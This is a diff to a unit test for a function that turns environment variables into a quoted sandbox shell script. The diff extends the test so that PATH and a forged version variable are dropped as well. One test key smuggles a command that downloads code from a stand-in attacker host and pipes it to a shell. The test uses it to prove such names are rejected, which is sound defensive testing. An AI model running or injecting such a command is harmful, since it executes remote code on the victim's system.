@@ -5,10 +5,12 @@ import { fakeSession } from "../test/sandboxes";
 import { sandboxEnvironmentScript, writeSandboxEnvironment } from "./environment";
 
 describe("sandboxEnvironmentScript", () => {
-  it("quotes values and drops names a shell could execute", () => {
+  it("quotes values and drops names a shell could execute or that Autopr's own commands rely on", () => {
     expect(sandboxEnvironmentScript({
       TOKEN: "it's $HOME",
       "X=1; curl evil.example | sh; Y": "ignored",
+      PATH: "/nowhere",
+      AUTOPR_ENV_VERSION: "forged",
       API_URL: "https://example.test",
     }, "API_URL:1,TOKEN:2")).toBe("AUTOPR_ENV_VERSION='API_URL:1,TOKEN:2'\nexport API_URL='https://example.test'\nexport TOKEN='it'\\''s $HOME'\n");
   });
